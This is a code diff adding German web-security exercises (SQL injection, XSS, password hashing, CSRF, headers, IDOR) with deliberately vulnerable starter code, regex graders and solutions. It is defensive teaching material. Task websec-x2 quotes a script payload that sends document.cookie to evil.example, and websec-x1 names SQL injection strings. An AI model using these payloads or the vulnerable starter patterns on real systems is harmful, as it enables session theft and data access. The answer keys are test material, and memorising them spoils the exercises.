@@ -2,7 +2,7 @@
 (function(){
 var W=window.RP_WS,L=W.L,need=W.need,bad=W.bad;
 W.add('websec',[
-{id:'websec-w1',modules:['ws-m1'],level:'schwer',type:'run',language:'javascript',functionName:'escapeHtml',functionNames:['escapeHtml','safeRedirect'],
+{id:'websec-w1',modules:['ws-m1'],lesson:'ws-m1-l3',level:'schwer',type:'run',language:'javascript',functionName:'escapeHtml',functionNames:['escapeHtml','safeRedirect'],
   title:'Ausgabe kodieren und Weiterleitungen absichern',
   text:'Implementiere die zwei Schutzfunktionen, die XSS und Open Redirect verhindern.',
   details:['escapeHtml(value): wandelt & < > " \' in &amp; &lt; &gt; &quot; &#39; um (& zuerst!). null und undefined ergeben "", andere Werte werden zuerst mit String(value) in Text verwandelt.','safeRedirect(target, allowedHosts): gibt target zurück, wenn es ein relativer Pfad ist (beginnt mit genau einem "/", nicht mit "//" und nicht mit "/\\"), oder eine http/https-Adresse, deren hostname exakt in allowedHosts steht. In allen anderen Fällen (auch bei Nicht-Text, leerem Text, javascript:-Adressen oder ähnlich aussehenden Hosts) gib "/" zurück.','Nutze new URL(target) zum Zerlegen, nicht Teilstring-Suche oder includes.'],
@@ -34,7 +34,7 @@ W.add('websec',[
   solution:L('function escapeHtml(value) {','  if (value === null || value === undefined) return "";','  return String(value)','    .replace(/&/g, "&amp;")','    .replace(/</g, "&lt;")','    .replace(/>/g, "&gt;")','    .replace(/"/g, "&quot;")','    .replace(/\'/g, "&#39;");','}','','function safeRedirect(target, allowedHosts) {','  if (typeof target !== "string" || target === "") return "/";','  if (target.startsWith("/")) {','    return target.startsWith("//") || target.startsWith("/\\\\") ? "/" : target;','  }','  try {','    const url = new URL(target);','    const web = url.protocol === "https:" || url.protocol === "http:";','    return web && url.username === "" && allowedHosts.includes(url.hostname) ? target : "/";','  } catch {','    return "/";','  }','}'),
   hint:'Kodiere beim AUSGEBEN, passend zum Ziel (hier HTML). Bei Weiterleitungen gilt: Erlaube nur, was du ausdrücklich kennst (Allowlist), und zerlege Adressen mit einem echten Parser.',
   why:'XSS und Open Redirect entstehen, wenn Eingaben als Code oder als Ziel vertraut werden. Kodierung und Allowlist machen aus Fremddaten wieder harmlose Daten.'},
-{id:'websec-w2',modules:['ws-m2'],level:'schwer',type:'write',language:'javascript',rows:40,
+{id:'websec-w2',modules:['ws-m2'],lesson:'ws-m2-l3',level:'schwer',type:'write',language:'javascript',rows:40,
   title:'Header, Cookies und Passwort-Hashing',
   text:'Schreibe security.js (ES-Modul) mit einer Middleware für Sicherheits-Header, den Sitzungs-Cookie-Optionen und Funktionen zum Hashen und Prüfen von Passwörtern.',
   details:['import { randomBytes, scrypt, timingSafeEqual } from "node:crypto"; und import { promisify } from "node:util"; const scryptAsync = promisify(scrypt);','export function securityHeaders(req, res, next): erzeugt pro Antwort ein nonce (randomBytes(16).toString("base64")), legt es in res.locals.cspNonce ab und setzt mit res.setHeader: Content-Security-Policy (default-src \'self\'; script-src \'self\' \'nonce-${nonce}\'; object-src \'none\'; base-uri \'none\'; frame-ancestors \'none\'), Strict-Transport-Security (max-age=63072000; includeSubDomains), X-Content-Type-Options: nosniff, Referrer-Policy: strict-origin-when-cross-origin. Danach next().','export const sessionCookie = Object.freeze({ name: "__Host-sid", options: { httpOnly: true, secure: true, sameSite: "lax", path: "/", maxAge: 3_600_000 } }).','export async function hashPassword(password): salt = randomBytes(16), hash = await scryptAsync(password, salt, 64); Ergebnis "scrypt$" + salt.toString("hex") + "$" + hash.toString("hex").','export async function verifyPassword(password, stored): zerlegt stored mit split("$"), berechnet den Hash mit dem Salt neu und vergleicht mit timingSafeEqual (nie mit ===).','Kein unsafe-inline, kein md5/sha1 für Passwörter, kein Math.random für Zufall.'],
@@ -65,4 +65,110 @@ W.add('websec',[
   hint:'Das Nonce ist ein Einmalwert pro Antwort: Nur Skripte, die es tragen, laufen. Passwort-Hashes müssen absichtlich langsam sein und ein eigenes Salt haben.',
   why:'Header, Cookie-Flags und ein langsamer Passwort-Hash sind die drei Schichten, die einen Angriff nach dem anderen ausbremsen: XSS, Sitzungsklau und Auslesen der Datenbank.'}
 ]);
+var tasks_websec=[
+  {id:'websec-x1',modules:['ws-m1'],lesson:'ws-m1-l2',level:'leicht',type:'write',language:'php',rows:10,
+    title:'Kurssuche mit Prepared Statement',
+    text:'Die Kursseite lädt einen Kurs über den Slug aus der Adresse. Mit dem Slug x\' OR \'1\'=\'1 liefert sie einen beliebigen Kurs, mit einem UNION sogar fremde Tabellen. Ersetze die Verkettung durch ein Prepared Statement.',
+    details:['Nutze $pdo->prepare() mit einem Platzhalter (:slug oder ?) im SQL-Text.','Übergib $slug erst in execute(), zum Beispiel execute([\'slug\' => $slug]).','Lies das Ergebnis mit fetch(PDO::FETCH_ASSOC) aus dem Statement.'],
+    starter:L('<?php','function findCourse(PDO $pdo, string $slug): ?array','{','    $sql = "SELECT id, title FROM courses WHERE slug = \'" . $slug . "\'";','    $row = $pdo->query($sql)->fetch(PDO::FETCH_ASSOC);','    return $row ?: null;','}'),
+    rules:[
+      need('prepare mit Platzhalter',/\$pdo\s*->\s*prepare\s*\(\s*(["'])SELECT\s+id\s*,\s*title\s+FROM\s+courses\s+WHERE\s+slug\s*=\s*(?::slug|\?)\s*\1\s*\)/i,/SELECT/i),
+      need('execute mit $slug',/->\s*execute\s*\(\s*\[\s*(?:(["']):?slug\1\s*=>\s*)?\$slug\s*\]\s*\)/,/SELECT/i),
+      need('fetch aus dem Statement',/\$\w+\s*->\s*fetch\s*\(\s*PDO::FETCH_ASSOC\s*\)/),
+      bad(/["'][^"'\n]*\b(?:SELECT|WHERE)\b[^\n]*["']\s*\.\s*\$|"[^"\n]*\b(?:SELECT|WHERE)\b[^"\n]*\$\w+/i,'Eingaben im SQL-Text werden Teil des Befehls. Setze einen Platzhalter und übergib den Wert in execute().'),
+      bad(/->\s*query\s*\(\s*\$/,'query() führt den Text ungeprüft aus. Mit Benutzereingaben nimmst du prepare() und execute().'),
+      bad(/\b(?:addslashes|mysqli_real_escape_string)\s*\(|->\s*quote\s*\(/,'Maskieren von Hand ist fehleranfällig und hängt vom Zeichensatz ab. Ein Platzhalter trennt Daten und Befehl sicher.')
+    ],
+    solution:L('<?php','function findCourse(PDO $pdo, string $slug): ?array','{','    $stmt = $pdo->prepare(\'SELECT id, title FROM courses WHERE slug = :slug\');','    $stmt->execute([\'slug\' => $slug]);','    $row = $stmt->fetch(PDO::FETCH_ASSOC);','    return $row ?: null;','}'),
+    hint:'Der SQL-Text ist eine feste Vorlage. Der Wert reist getrennt davon zur Datenbank und kann den Befehl deshalb nicht mehr verändern.',
+    why:'Bei einem Prepared Statement wird die Struktur der Abfrage vor dem Wert festgelegt. Ein Anführungszeichen im Slug bleibt ein Zeichen im Wert. Für PDO mit MySQL sollte zusätzlich PDO::ATTR_EMULATE_PREPARES auf false stehen, damit echte serverseitige Statements laufen. Prüfe manuell: Rufe die Seite mit slug=x\' OR \'1\'=\'1 auf. Statt eines fremden Kurses erscheint „nicht gefunden“, und im Query-Log der Datenbank steht der Slug als Parameter.'},
+  {id:'websec-x2',modules:['ws-m1'],lesson:'ws-m1-l3',level:'leicht',type:'write',language:'php',rows:8,
+    title:'Kommentare kodiert ausgeben',
+    text:'Im Kursforum hat jemand als Namen <script>fetch(\'//evil.example?c=\'+document.cookie)</script> eingetragen. Jeder, der die Kommentare liest, führt das Skript aus. Kodiere alle drei Ausgaben für HTML.',
+    details:['Gib jede Ausgabe mit htmlspecialchars(…, ENT_QUOTES, \'UTF-8\') aus. ENT_QUOTES kodiert auch einfache Anführungszeichen, das schützt das title-Attribut.','Lass die Daten in der Datenbank unverändert. Kodiert wird beim Ausgeben.','Kein strip_tags: Es verändert harmlose Texte wie „a < b“ und schützt Attribute nicht.'],
+    starter:L('<?php foreach ($comments as $comment): ?>','  <p class="author" title="<?= $comment[\'author\'] ?>"><?= $comment[\'author\'] ?></p>','  <p><?= $comment[\'text\'] ?></p>','<?php endforeach; ?>'),
+    rules:[
+      need('alle drei Ausgaben mit htmlspecialchars',/<\?=\s*htmlspecialchars\s*\(\s*\$comment\s*\[\s*(["'])(?:author|text)\1\s*\]\s*(?:,[^)]*)?\)\s*;?\s*\?>/,/<\?=/,3),
+      need('Text des Kommentars kodiert',/<\?=\s*htmlspecialchars\s*\(\s*\$comment\s*\[\s*(["'])text\1\s*\]/),
+      bad(/<\?=\s*\$/,'Diese Ausgabe ist nicht kodiert. HTML im Text wird so vom Browser ausgeführt.'),
+      bad(/\b(?:strip_tags|html_entity_decode|addslashes)\s*\(/,'Diese Funktion kodiert nicht für HTML. Nutze htmlspecialchars.'),
+      bad(/\bENT_NOQUOTES\b/,'Ohne kodierte Anführungszeichen kann ein Name aus dem title-Attribut ausbrechen.')
+    ],
+    solution:L('<?php foreach ($comments as $comment): ?>','  <p class="author" title="<?= htmlspecialchars($comment[\'author\'], ENT_QUOTES, \'UTF-8\') ?>"><?= htmlspecialchars($comment[\'author\'], ENT_QUOTES, \'UTF-8\') ?></p>','  <p><?= htmlspecialchars($comment[\'text\'], ENT_QUOTES, \'UTF-8\') ?></p>','<?php endforeach; ?>'),
+    hint:'Kodieren gehört an die Stelle, an der Daten in HTML landen. Wer früher kodiert, kodiert doppelt oder vergisst einen Ausgabeweg.',
+    why:'htmlspecialchars wandelt & < > " und \' in Entitäten um. Der Browser zeigt sie als Zeichen an, statt sie als Markup zu lesen. Seit PHP 8.1 ist ENT_QUOTES | ENT_SUBSTITUTE die Voreinstellung; ausdrücklich geschrieben bleibt es auch in älterem Code eindeutig. Für href, Skripte und CSS reicht HTML-Kodierung nicht, dort gelten eigene Regeln. Prüfe manuell: Lege einen Kommentar mit dem Namen <b>x</b>" onmouseover="alert(1) an. Er erscheint wörtlich als Text, und die Entwicklerwerkzeuge zeigen im title-Attribut &quot;.'},
+  {id:'websec-x3',modules:['ws-m2'],lesson:'ws-m2-l1',level:'leicht',type:'write',language:'php',rows:13,
+    title:'Passwörter mit Argon2id speichern',
+    text:'Bei einem Datenleck einer anderen Lernplattform waren MD5-Hashes nach einer Nacht geknackt. Bei dir stehen Passwörter genauso in der Datenbank. Stelle Registrierung und Anmeldung auf password_hash und password_verify um.',
+    details:['registerUser: $hash = password_hash($password, PASSWORD_ARGON2ID). Salt und Parameter stecken im Ergebnis, eine eigene Salt-Spalte brauchst du nicht.','checkLogin: return password_verify($password, $storedHash). Vergleiche Hashes nie selbst mit === oder ==.'],
+    starter:L('<?php','function registerUser(PDO $pdo, string $email, string $password): void','{','    $hash = md5($password);','    $stmt = $pdo->prepare(\'INSERT INTO users (email, password_hash) VALUES (?, ?)\');','    $stmt->execute([$email, $hash]);','}','','function checkLogin(string $password, string $storedHash): bool','{','    return md5($password) === $storedHash;','}'),
+    rules:[
+      need('password_hash mit PASSWORD_ARGON2ID',/\$hash\s*=\s*password_hash\s*\(\s*\$password\s*,\s*PASSWORD_ARGON2ID\s*(?:,[^)]*)?\)/,/\$hash\s*=/),
+      need('password_verify im Login',/return\s+password_verify\s*\(\s*\$password\s*,\s*\$storedHash\s*\)\s*;/,/function\s+checkLogin/),
+      need('Hash wird gespeichert',/->\s*execute\s*\(\s*\[\s*\$email\s*,\s*\$hash\s*\]\s*\)/),
+      bad(/\b(?:md5|sha1|crypt|hash)\s*\(/,'Schnelle Hashes sind für Passwörter ungeeignet: Eine Grafikkarte prüft Milliarden pro Sekunde. Nutze password_hash.'),
+      bad(/\$storedHash\s*!?==?=?|!?===?\s*\$storedHash/,'Vergleiche Hashes nicht selbst. password_verify liest Verfahren und Salt aus dem gespeicherten Hash und vergleicht zeitkonstant.'),
+      bad(/['"]salt['"]\s*=>/,'Die Option salt ist seit PHP 8.0 entfernt. password_hash erzeugt selbst ein zufälliges Salt.')
+    ],
+    solution:L('<?php','function registerUser(PDO $pdo, string $email, string $password): void','{','    $hash = password_hash($password, PASSWORD_ARGON2ID);','    $stmt = $pdo->prepare(\'INSERT INTO users (email, password_hash) VALUES (?, ?)\');','    $stmt->execute([$email, $hash]);','}','','function checkLogin(string $password, string $storedHash): bool','{','    return password_verify($password, $storedHash);','}'),
+    hint:'password_hash liefert einen Text wie $argon2id$v=19$m=65536,t=4,p=1$…, der Verfahren, Kosten und Salt enthält. password_verify braucht deshalb nur Passwort und diesen Text.',
+    why:'Argon2id ist absichtlich langsam und speicherhungrig und erhält für jedes Passwort ein eigenes Salt. Das macht massenhaftes Raten teuer. OWASP empfiehlt Argon2id an erster Stelle. Bestehende MD5-Hashes migrierst du beim nächsten Login, password_needs_rehash hilft bei späteren Parameteränderungen. Prüfe manuell: php -r "var_dump(defined(\'PASSWORD_ARGON2ID\'));" muss true zeigen (PHP mit Argon2-Unterstützung). Zwei Registrierungen mit demselben Passwort erzeugen verschiedene Hashes, und der Login klappt trotzdem.'},
+  {id:'websec-x4',modules:['ws-m1'],lesson:'ws-m1-l4',level:'mittel',type:'write',language:'php',rows:22,
+    title:'CSRF-Token sicher erzeugen und prüfen',
+    text:'Über ein verstecktes Formular auf einer fremden Seite wurden Lernenden Kurse abgemeldet. Das Projekt hat schon ein CSRF-Token, aber es ist aus der Uhrzeit berechnet und wird mit != verglichen. Ein fehlendes Feld erzeugt außerdem eine Warnung. Mach Erzeugung und Prüfung sicher.',
+    details:['csrfToken: Erzeuge das Token mit bin2hex(random_bytes(32)).','requireValidCsrf: Lies $_POST[\'csrf\'] ?? \'\' und $_SESSION[\'csrf\'] ?? \'\' in die Variablen $sent und $expected.','Lehne mit http_response_code(403) und exit ab, wenn $sent kein String ist, $expected leer ist oder hash_equals($expected, $sent) false ergibt.'],
+    starter:L('<?php','session_start();','','function csrfToken(): string','{','    if (empty($_SESSION[\'csrf\'])) {','        $_SESSION[\'csrf\'] = md5((string) time());','    }','    return $_SESSION[\'csrf\'];','}','','function requireValidCsrf(): void','{','    if ($_POST[\'csrf\'] != $_SESSION[\'csrf\']) {','        http_response_code(403);','        exit;','    }','}'),
+    rules:[
+      need('Token aus random_bytes(32)',/\$_SESSION\s*\[\s*(["'])csrf\1\s*\]\s*=\s*bin2hex\s*\(\s*random_bytes\s*\(\s*32\s*\)\s*\)/,/function\s+csrfToken/),
+      need('$sent mit ?? \'\'',/\$sent\s*=\s*\$_POST\s*\[\s*(["'])csrf\1\s*\]\s*\?\?\s*(["'])\2/,/function\s+requireValidCsrf/),
+      need('$expected mit ?? \'\'',/\$expected\s*=\s*\$_SESSION\s*\[\s*(["'])csrf\1\s*\]\s*\?\?\s*(["'])\2/,/function\s+requireValidCsrf/),
+      need('leeres Sitzungstoken ablehnen',/function\s+requireValidCsrf[\s\S]*(?:\$expected\s*===\s*(?:''|"")|(?:''|"")\s*===\s*\$expected|\bempty\s*\(\s*\$expected\s*\))/,/function\s+requireValidCsrf/),
+      need('$sent muss ein String sein',/!\s*is_string\s*\(\s*\$sent\s*\)/,/function\s+requireValidCsrf/),
+      need('Vergleich mit hash_equals($expected, $sent)',/!\s*hash_equals\s*\(\s*\$expected\s*,\s*\$sent\s*\)/,/function\s+requireValidCsrf/),
+      need('403 und exit bei Fehler',/http_response_code\s*\(\s*403\s*\)\s*;\s*exit\b/),
+      bad(/\b(?:md5|sha1|uniqid|rand|mt_rand|time|microtime)\s*\(/,'Uhrzeit und einfache Zufallszahlen sind vorhersagbar. Nutze random_bytes.'),
+      bad(/\$\w+(?:\s*\[[^\]]*\])?\s*(?:!==?|===?)\s*\$\w+/,'Vergleiche Token mit hash_equals: Ein normaler Vergleich bricht beim ersten falschen Zeichen ab und verrät das über die Laufzeit.'),
+      bad(/\$_(?:GET|REQUEST)\s*\[\s*(["'])csrf\1/,'Das Token gehört in den POST-Body. In der Adresse landet es in Protokollen und im Referer.')
+    ],
+    solution:L('<?php','session_start();','','function csrfToken(): string','{','    if (empty($_SESSION[\'csrf\'])) {','        $_SESSION[\'csrf\'] = bin2hex(random_bytes(32));','    }','    return $_SESSION[\'csrf\'];','}','','function requireValidCsrf(): void','{','    $sent = $_POST[\'csrf\'] ?? \'\';','    $expected = $_SESSION[\'csrf\'] ?? \'\';','    if (!is_string($sent) || $expected === \'\' || !hash_equals($expected, $sent)) {','        http_response_code(403);','        exit;','    }','}'),
+    hint:'Ein CSRF-Token schützt nur, wenn ein Angreifer es nicht erraten kann. hash_equals braucht für jeden Eingabewert dieselbe Zeit. Die Reihenfolge der Argumente ist: zuerst der bekannte Wert, dann die Eingabe.',
+    why:'Die fremde Seite kann ein Formular an deine Adresse schicken, und der Browser hängt das Sitzungs-Cookie an. Sie kennt aber das Token in der Sitzung nicht. random_bytes liefert kryptografisch sicheren Zufall. Zusätzlich hilft SameSite=Lax am Sitzungs-Cookie. Prüfe manuell: Schicke mit curl -X POST ein Formular ohne Feld csrf und eines mit falschem Wert. Beide Antworten tragen den Status 403, und im Fehlerprotokoll steht keine Warnung „Undefined array key“.'},
+  {id:'websec-x5',modules:['ws-m2'],lesson:'ws-m2-l3',level:'mittel',type:'write',language:'http',rows:12,
+    title:'Antwort-Header der Lernseite härten',
+    text:'Ein Sicherheitsscan der Lernseite meldet: keine CSP, kein HSTS, ein Sitzungs-Cookie ohne Flags und eine verratene PHP-Version. Schreibe die Kopfzeilen der Antwort so, dass alle vier Befunde behoben sind.',
+    details:['Content-Security-Policy: default-src \'self\'; object-src \'none\'; base-uri \'none\'; frame-ancestors \'none\'.','Strict-Transport-Security: max-age=31536000; includeSubDomains und X-Content-Type-Options: nosniff.','Set-Cookie: Cookie-Name __Host-sid mit Wert 9f3b2c, dazu Path=/, Secure, HttpOnly und SameSite=Lax. Ohne Domain-Attribut.','Entferne X-Powered-By. Statuszeile, Content-Type und Body bleiben.'],
+    starter:L('HTTP/1.1 200 OK','Content-Type: text/html; charset=utf-8','Set-Cookie: sid=9f3b2c; Path=/','X-Powered-By: PHP/8.4.1','','<!doctype html>'),
+    rules:[
+      need('Statuszeile und Content-Type bleiben',/^HTTP\/1\.1\s+200\s+OK\s*\n(?:[^\n]+\n)*?Content-Type:\s*text\/html;\s*charset=utf-8\s*$/im),
+      need('CSP mit den vier Direktiven',/^Content-Security-Policy:(?=[^\n]*\bdefault-src\s+'self'\s*(?:;|$))(?=[^\n]*\bobject-src\s+'none'\s*(?:;|$))(?=[^\n]*\bbase-uri\s+'none'\s*(?:;|$))(?=[^\n]*\bframe-ancestors\s+'none'\s*(?:;|$))[^\n]*$/im,/^HTTP/m),
+      need('HSTS für ein Jahr mit Subdomains',/^Strict-Transport-Security:\s*max-age=31536000\s*;\s*includeSubDomains\s*(?:;\s*preload\s*)?$/im,/^HTTP/m),
+      need('X-Content-Type-Options: nosniff',/^X-Content-Type-Options:\s*nosniff\s*$/im,/^HTTP/m),
+      need('Cookie __Host-sid mit Path=/, Secure, HttpOnly, SameSite',/^Set-Cookie:\s*__Host-sid=9f3b2c(?=[^\n]*;\s*Path=\/\s*(?:;|$))(?=[^\n]*;\s*Secure\s*(?:;|$))(?=[^\n]*;\s*HttpOnly\s*(?:;|$))(?=[^\n]*;\s*SameSite=(?:Lax|Strict)\s*(?:;|$))[^\n]*$/im,/^Set-Cookie/im),
+      bad(/^X-Powered-By:/im,'X-Powered-By verrät Software und Version. Angreifer suchen damit gezielt nach bekannten Lücken.'),
+      bad(/'unsafe-(?:inline|eval)'|script-src[^\n;]*\*/i,'Damit erlaubt die CSP wieder eingeschleuste Skripte.'),
+      bad(/^Set-Cookie:[^\n]*;\s*(?:Domain=|SameSite=None\b)/im,'Ein __Host-Cookie darf kein Domain-Attribut haben, und SameSite=None schickt es bei fremden Anfragen mit.'),
+      bad(/^Set-Cookie:\s*sid=/im,'Ohne das Präfix __Host- kann eine Subdomain das Cookie überschreiben.')
+    ],
+    solution:L('HTTP/1.1 200 OK','Content-Type: text/html; charset=utf-8','Content-Security-Policy: default-src \'self\'; object-src \'none\'; base-uri \'none\'; frame-ancestors \'none\'','Strict-Transport-Security: max-age=31536000; includeSubDomains','X-Content-Type-Options: nosniff','Set-Cookie: __Host-sid=9f3b2c; Path=/; Secure; HttpOnly; SameSite=Lax','','<!doctype html>'),
+    hint:'Jeder Header schließt eine Tür: CSP gegen eingeschleuste Skripte und fremde Rahmen, HSTS gegen HTTP-Downgrade, nosniff gegen geratene Inhaltstypen, Cookie-Flags gegen Diebstahl der Sitzung.',
+    why:'Das Präfix __Host- zwingt den Browser, das Cookie nur mit Secure, Path=/ und ohne Domain anzunehmen. HttpOnly hält es von JavaScript fern, SameSite=Lax von den meisten fremden Anfragen. frame-ancestors \'none\' ersetzt X-Frame-Options gegen Clickjacking. Prüfe manuell: curl -sI https://deine-seite.example zeigt die Kopfzeilen ohne X-Powered-By, und in den Entwicklerwerkzeugen unter „Anwendung → Cookies“ sind bei __Host-sid HttpOnly, Secure und Lax gesetzt.'},
+  {id:'websec-x6',modules:['ws-m1'],lesson:'ws-m1-l5',level:'mittel',type:'write',language:'php',rows:14,
+    title:'Rechnungen nur für den Besitzer',
+    text:'Wer in /invoice.php?id=1041 die Zahl auf 1042 ändert, sieht die Rechnung einer anderen Person (IDOR). Lade die Rechnung nur, wenn sie der angemeldeten Person gehört, und antworte sonst genauso wie bei einer unbekannten ID.',
+    details:['Erweitere die Abfrage um AND user_id = ? und übergib in execute() $invoiceId und $currentUserId. $currentUserId kommt aus der Sitzung, nie aus der Anfrage.','Fremde und nicht vorhandene Rechnungen enden beide mit http_response_code(404). Ein 403 würde verraten, dass die ID existiert.'],
+    starter:L('<?php','function showInvoice(PDO $pdo, int $currentUserId, int $invoiceId): array','{','    $stmt = $pdo->prepare(\'SELECT id, total, pdf_path FROM invoices WHERE id = ?\');','    $stmt->execute([$invoiceId]);','    $invoice = $stmt->fetch(PDO::FETCH_ASSOC);','    if ($invoice === false) {','        http_response_code(404);','        exit;','    }','    return $invoice;','}'),
+    rules:[
+      need('Abfrage prüft id und user_id',/prepare\s*\(\s*(["'])SELECT\s+id\s*,\s*total\s*,\s*pdf_path\s+FROM\s+invoices\s+WHERE\s+(?:id\s*=\s*(?:\?|:\w+)\s+AND\s+user_id\s*=\s*(?:\?|:\w+)|user_id\s*=\s*(?:\?|:\w+)\s+AND\s+id\s*=\s*(?:\?|:\w+))\s*\1/i,/SELECT/i),
+      need('execute mit $invoiceId und $currentUserId',/->\s*execute\s*\(\s*\[(?=[^\]]*\$invoiceId\b)(?=[^\]]*\$currentUserId\b)[^\]]*\]\s*\)/,/->\s*execute/),
+      need('404 bei fremder oder fehlender Rechnung',/if\s*\(\s*(?:\$invoice\s*===\s*false|false\s*===\s*\$invoice|!\s*\$invoice)\s*\)\s*\{\s*http_response_code\s*\(\s*404\s*\)\s*;\s*exit\s*;\s*\}/),
+      bad(/http_response_code\s*\(\s*403\s*\)/,'Ein 403 bestätigt, dass die Rechnung existiert. Antworte wie bei einer unbekannten ID mit 404.'),
+      bad(/\$_(?:GET|POST|REQUEST|COOKIE)\s*\[\s*(["'])user_?id\1/i,'Die Benutzer-ID aus der Anfrage kann jeder ändern. Sie kommt aus der Sitzung.'),
+      bad(/["'][^"'\n]*\bWHERE\b[^\n]*["']\s*\.\s*\$|"[^"\n]*\bWHERE\b[^"\n]*\$\w+/i,'Setze Werte nicht in den SQL-Text. Nutze Platzhalter.')
+    ],
+    solution:L('<?php','function showInvoice(PDO $pdo, int $currentUserId, int $invoiceId): array','{','    $stmt = $pdo->prepare(\'SELECT id, total, pdf_path FROM invoices WHERE id = ? AND user_id = ?\');','    $stmt->execute([$invoiceId, $currentUserId]);','    $invoice = $stmt->fetch(PDO::FETCH_ASSOC);','    if ($invoice === false) {','        http_response_code(404);','        exit;','    }','    return $invoice;','}'),
+    hint:'Eine ID in der Adresse ist kein Beweis für Berechtigung. Die Datenbank soll nur Datensätze liefern, die zur angemeldeten Person gehören.',
+    why:'Die Prüfung in der Abfrage selbst kann man nicht vergessen, wenn später neue Felder dazukommen. Gleiche Antworten für „fremd“ und „nicht vorhanden“ verhindern, dass jemand gültige IDs durchprobiert. Prüfe manuell: Melde dich mit zwei Konten an und rufe als Konto B die Rechnungs-ID von Konto A auf. Die Antwort ist 404 und gleicht der für eine ID, die es nicht gibt.'}
+];
+W.add('websec',tasks_websec);
+W.order('websec');
 })();
